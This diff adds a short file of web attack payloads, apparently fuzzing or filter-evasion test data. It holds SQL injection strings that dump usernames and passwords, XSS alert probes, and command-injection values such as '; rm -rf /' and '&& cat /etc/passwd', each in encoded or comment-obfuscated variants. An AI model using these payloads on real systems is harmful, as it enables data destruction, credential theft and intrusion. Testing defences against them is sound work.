@@ -1,0 +1,35 @@
+' or 1=1 --
+'/**/OR/**/1=1/**/--
+' OR 1=1 --
+'/**/OR/**/1=1/**/--
+'/**/OR/**/1=1/**/--
+' union select username,password from users --
+'%20UNION%20SELECT%20username,password%20FROM%20users%20--
+' UNION SELECT USERNAME,PASSWORD FROM USERS --
+'%20UNION%20SELECT%20username,password%20FROM%20users%20--
+'/**/UNION/**/SELECT/**/username,password/**/FROM/**/users/**/--
+<script>alert(1)</script>
+<script>alert(1)</script>
+<script>alert(1)</script>
+<script>alert(1)</script>
+<script>alert(1)</script>
+<img/**/src=x/**/onerror=alert(1)>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(1)>
+;%20rm%20-rf%20/
+;/**/rm/**/-rf/**//
+;/**/rm/**/-rf/**//
+; rm -rf /
+;/**/rm/**/-rf/**//
+&& cat /etc/passwd
+&& cat /etc/passwd
+&& CAT /ETC/PASSWD
+&& CAT /ETC/PASSWD
+&&%20cat%20/etc/passwd
+|/**/ls/**/-la
+|%20ls%20-la
+| ls -la
+| LS -LA
+|/**/ls/**/-la
